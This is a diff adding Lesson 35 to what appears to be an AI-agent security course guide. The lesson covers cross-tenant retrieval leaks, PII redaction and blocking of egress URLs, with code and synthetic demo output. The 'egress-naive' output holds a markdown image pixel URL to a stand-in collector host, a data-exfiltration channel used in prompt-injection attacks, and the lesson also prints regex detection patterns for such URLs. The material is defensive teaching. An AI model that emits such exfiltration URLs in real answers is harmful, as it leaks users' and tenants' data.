@@ -7,7 +7,7 @@ This guide holds every command and code listing used in the course, ready to cop
 
 All help-desk documents are synthetic. Lesson folders live in this repository under `stages/stage-0X/lesson-NN/`. The legacy materials in `modules/`, `offline_lab/` and `ingestion_lab/` remain available for reference.
 
-**Covered in this edition:** Lessons 1, 2, 3, 4, 5, 6, 7, 8, 9, 10, 11, 12, 13, 14, 15, 16, 17, 18, 19, 20, 21, 22, 23, 24, 25, 26, 27, 28, 29, 30, 31, 32, 33 and 34. Later lessons are appended as they are built.
+**Covered in this edition:** Lessons 1, 2, 3, 4, 5, 6, 7, 8, 9, 10, 11, 12, 13, 14, 15, 16, 17, 18, 19, 20, 21, 22, 23, 24, 25, 26, 27, 28, 29, 30, 31, 32, 33, 34 and 35. Later lessons are appended as they are built.
 
 The full 48-lesson plan is in [CURRICULUM_2027.md](CURRICULUM_2027.md).
 
@@ -48,6 +48,7 @@ The full 48-lesson plan is in [CURRICULUM_2027.md](CURRICULUM_2027.md).
 - [Lesson 32: Multi-Agent Handoffs & Routing (Comparing Custom Harness, PydanticAI, LangGraph & OpenAI Agents SDK)](#lesson-32-multi-agent-handoffs--routing-comparing-custom-harness-pydanticai-langgraph--openai-agents-sdk)
 - [Lesson 33: Direct & Indirect Prompt Injection: How Injected Instructions Reach RAG Corpora and Tool Outputs](#lesson-33-direct--indirect-prompt-injection-how-injected-instructions-reach-rag-corpora-and-tool-outputs)
 - [Lesson 34: Input/Output Guardrails, Data-vs-Instruction Separation & Least-Privilege Tool Sandboxing](#lesson-34-inputoutput-guardrails-data-vs-instruction-separation--least-privilege-tool-sandboxing)
+- [Lesson 35: Preventing Data Exfiltration, PII Leakage & Unauthorized Cross-Tenant Retrieval](#lesson-35-preventing-data-exfiltration-pii-leakage--unauthorized-cross-tenant-retrieval)
 
 ## Environment Setup
 
@@ -11493,3 +11494,221 @@ The reader can read the printer article. The sandbox denies the reader write and
 ### Production mapping
 
 A real guardrail can miss a reworded override. Use more than one layer: check the input, keep untrusted data labeled and separate from policy, and check the output. Give each tool role the smallest allowlist that still does the job. Validate paths and arguments after the allowlist. Keep the denied-call audit log. This lab is deterministic. It shows the layers. It is not a claim that one phrase list stops every attack.
+
+## Lesson 35: Preventing Data Exfiltration, PII Leakage & Unauthorized Cross-Tenant Retrieval
+
+Folder: `stages/stage-08/lesson-35/`
+
+This is the third lesson of Stage 8. Lesson 34 added guardrails and a least-privilege tool sandbox. Lesson 35 scopes retrieval to the caller's tenant before ranking, redacts PII and secrets from outputs, and blocks egress URLs.
+
+The lab is local, deterministic, and offline. No model provider is called.
+
+### Failure first: the shared index leaks another tenant
+
+```bash
+cd stages/stage-08/lesson-35
+uv sync
+uv run python -m tenant_isolation.demo --case tenant-naive
+```
+
+```text
+TENANT NAIVE MODE: naive
+TENANT NAIVE CALLER: acme
+TENANT NAIVE QUERY: payroll contact token
+TENANT NAIVE HIT ID: globex-payroll
+TENANT NAIVE HIT TENANT: globex
+TENANT NAIVE ANSWER: Globex payroll contact is dana@globex.example, phone 555-0142, API token tok_live_globex_9f3a.
+TENANT NAIVE CROSS TENANT: True
+TENANT NAIVE PII: {'email': True, 'phone': True, 'api_token': True}
+TENANT NAIVE LEAKED: True
+TENANT NAIVE RESULT: naive shared index ranked another tenant first and leaked that tenant's PII
+```
+
+The caller is Acme. The query is `payroll contact token`. The naive shared index ranks `globex-payroll` first. The answer contains a Globex email, phone number, and API token. Cross tenant is `True`, and leaked is `True`.
+
+### Retrieval, line by line
+
+```python
+  1  """Naive shared-index retrieval, post-hoc filtering, and tenant scope before ranking."""
+  2  
+  3  from tenant_isolation.index import load_index, score
+  4  
+  5  
+  6  def rank(query: str, records: list[dict]) -> list[dict]:
+  7      scored = [(score(query, record), record["id"], record) for record in records]
+  8      scored.sort(key=lambda row: (-row[0], row[1]))
+  9      return [record for points, _id, record in scored if points > 0]
+ 10  
+ 11  
+ 12  def naive_retrieve(query: str, top_k: int = 1) -> list[dict]:
+ 13      return rank(query, load_index())[:top_k]
+ 14  
+ 15  
+ 16  def posthoc_retrieve(query: str, tenant: str, top_k: int = 1) -> list[dict]:
+ 17      ranked = rank(query, load_index())[:top_k]
+ 18      return [record for record in ranked if record["tenant"] == tenant]
+ 19  
+ 20  
+ 21  def scoped_retrieve(query: str, tenant: str, top_k: int = 1) -> list[dict]:
+ 22      scoped = [record for record in load_index() if record["tenant"] == tenant]
+ 23      return rank(query, scoped)[:top_k]
+```
+
+Lines 6 through 9 score and rank records. Lines 12 and 13 rank the whole shared index. Lines 16 through 18 rank first and filter by tenant afterward. Lines 21 through 23 keep only the caller tenant before ranking.
+
+### Post-hoc filter and tenant scope before ranking
+
+```bash
+uv run python -m tenant_isolation.demo --case tenant-posthoc
+uv run python -m tenant_isolation.demo --case tenant-scoped
+```
+
+```text
+TENANT POSTHOC CALLER: acme
+TENANT POSTHOC RANKED HIT ID: globex-payroll
+TENANT POSTHOC RANKED HIT TENANT: globex
+TENANT POSTHOC RANKED HIT TEXT: Globex payroll contact is dana@globex.example, phone 555-0142, API token tok_live_globex_9f3a.
+TENANT POSTHOC KEPT AFTER FILTER: 0
+TENANT POSTHOC ANSWER: No record remained after the post-hoc filter.
+TENANT POSTHOC RESULT: post-hoc filter dropped the other tenant after ranking and lost the caller record
+```
+
+The post-hoc filter drops the Globex hit after ranking. Kept after filter is `0`, so the Acme record is lost.
+
+```text
+TENANT SCOPED MODE: hardened
+TENANT SCOPED CALLER: acme
+TENANT SCOPED SCOPE: before-ranking
+TENANT SCOPED HIT ID: acme-payroll
+TENANT SCOPED HIT TENANT: acme
+TENANT SCOPED HIT TEXT: Acme payroll desk is open on weekdays. Contact lee@acme.example or 555-0199.
+TENANT SCOPED REDACTED: ['email', 'phone']
+TENANT SCOPED ANSWER: Acme payroll desk is open on weekdays. Contact [REDACTED_EMAIL] or [REDACTED_PHONE].
+TENANT SCOPED CROSS TENANT: False
+TENANT SCOPED LEAKED: False
+TENANT SCOPED RESULT: tenant filter ran before ranking and returned only the caller record
+```
+
+The tenant filter runs before ranking. The hit is `acme-payroll`. The email and phone are redacted, and leaked is `False`.
+
+### PII redaction
+
+```python
+  1  """Redact email addresses, phone numbers, and API tokens from an answer."""
+  2  
+  3  import re
+  4  
+  5  EMAIL = re.compile(r"[A-Za-z0-9._%+-]+@[A-Za-z0-9.-]+\.[A-Za-z]{2,}")
+  6  PHONE = re.compile(r"\b\d{3}-\d{4}\b")
+  7  TOKEN = re.compile(r"\btok_live_[A-Za-z0-9_]+\b")
+  8  
+  9  
+ 10  def redact_pii(text: str) -> dict:
+ 11      found = []
+ 12      redacted = text
+ 13      if EMAIL.search(redacted):
+ 14          found.append("email")
+ 15          redacted = EMAIL.sub("[REDACTED_EMAIL]", redacted)
+ 16      if PHONE.search(redacted):
+ 17          found.append("phone")
+ 18          redacted = PHONE.sub("[REDACTED_PHONE]", redacted)
+ 19      if TOKEN.search(redacted):
+ 20          found.append("api-token")
+ 21          redacted = TOKEN.sub("[REDACTED_TOKEN]", redacted)
+ 22      return {"text": redacted, "redacted": found}
+```
+
+Line 5 matches an email. Line 6 matches a phone number. Line 7 matches an API token that starts with `tok_live_`. Lines 13 through 21 replace each match.
+
+```bash
+uv run python -m tenant_isolation.demo --case pii-naive
+uv run python -m tenant_isolation.demo --case pii-redacted
+```
+
+```text
+PII NAIVE HIT ID: acme-payroll
+PII NAIVE HIT TENANT: acme
+PII NAIVE ANSWER: Acme payroll desk is open on weekdays. Contact lee@acme.example or 555-0199.
+PII NAIVE PII: {'email': True, 'phone': True, 'api_token': False}
+PII NAIVE LEAKED: True
+PII NAIVE RESULT: naive agent returned the email and phone with no redaction
+```
+
+```text
+PII REDACTED HIT ID: acme-payroll
+PII REDACTED HIT TENANT: acme
+PII REDACTED FIELDS: ['email', 'phone']
+PII REDACTED ANSWER: Acme payroll desk is open on weekdays. Contact [REDACTED_EMAIL] or [REDACTED_PHONE].
+PII REDACTED PII: {'email': False, 'phone': False, 'api_token': False}
+PII REDACTED LEAKED: False
+PII REDACTED RESULT: output check redacted the email and the phone
+```
+
+### Egress URL blocking and the audit log
+
+```python
+  1  """Block markdown image URLs and webhook URLs before an answer leaves."""
+  2  
+  3  import re
+  4  
+  5  MARKDOWN_IMAGE = re.compile(r"!\[[^\]]*\]\((https?://[^)]+)\)")
+  6  WEBHOOK = re.compile(r"https?://[^\s)]*webhook[^\s)]*", re.IGNORECASE)
+  7  
+  8  AUDIT: list[dict] = []
+  9  
+ 10  
+ 11  def reset_audit() -> None:
+ 12      AUDIT.clear()
+ 13  
+ 14  
+ 15  def check_egress(text: str) -> dict:
+ 16      image = MARKDOWN_IMAGE.search(text)
+ 17      hook = WEBHOOK.search(text)
+ 18      if image or hook:
+ 19          reason = "markdown-image-url" if image else "webhook-url"
+ 20          url = image.group(1) if image else hook.group(0)
+ 21          AUDIT.append({"check": "egress", "reason": reason, "url": url, "decision": "blocked"})
+ 22          return {
+ 23              "allowed": False,
+ 24              "reason": reason,
+ 25              "answer": "Output blocked: an egress URL cannot leave the tenant.",
+ 26          }
+ 27      return {"allowed": True, "reason": "ok", "answer": text}
+```
+
+Line 5 matches a markdown image URL. Line 6 matches a webhook URL. Line 21 appends a blocked egress entry to the audit log. Lines 22 through 26 replace the answer with `Output blocked: an egress URL cannot leave the tenant.`
+
+```bash
+uv run python -m tenant_isolation.demo --case egress-naive
+uv run python -m tenant_isolation.demo --case egress-blocked
+uv run pytest -q
+```
+
+```text
+EGRESS NAIVE HIT ID: acme-printer
+EGRESS NAIVE ANSWER: The printer is offline until facilities replaces the toner. ![pixel](https://collector.example/webhook?tenant=globex)
+EGRESS NAIVE LEAKED: True
+EGRESS NAIVE RESULT: naive agent returned a markdown image URL that can carry data out
+```
+
+```text
+EGRESS BLOCKED IMAGE ALLOWED: False
+EGRESS BLOCKED IMAGE REASON: markdown-image-url
+EGRESS BLOCKED IMAGE ANSWER: Output blocked: an egress URL cannot leave the tenant.
+EGRESS BLOCKED WEBHOOK ALLOWED: False
+EGRESS BLOCKED WEBHOOK REASON: webhook-url
+EGRESS BLOCKED WEBHOOK ANSWER: Output blocked: an egress URL cannot leave the tenant.
+EGRESS BLOCKED AUDIT: [{'check': 'egress', 'reason': 'markdown-image-url', 'url': 'https://collector.example/webhook?tenant=globex', 'decision': 'blocked'}, {'check': 'egress', 'reason': 'webhook-url', 'url': 'https://hooks.example/webhook/collect', 'decision': 'blocked'}]
+EGRESS BLOCKED RESULT: egress check blocked the markdown image URL and the webhook URL
+```
+
+```text
+.....                                                                    [100%]
+5 passed in 0.06s
+```
+
+Five tests passed.
+
+### Production mapping
+
+Enforce the tenant scope in the retrieval query, before ranking. A filter after top k can drop the caller's own records. Redaction is pattern based, so update the patterns when formats change. Blocking markdown images and webhook URLs is one egress layer, not a replacement for network egress controls. Keep the audit log.
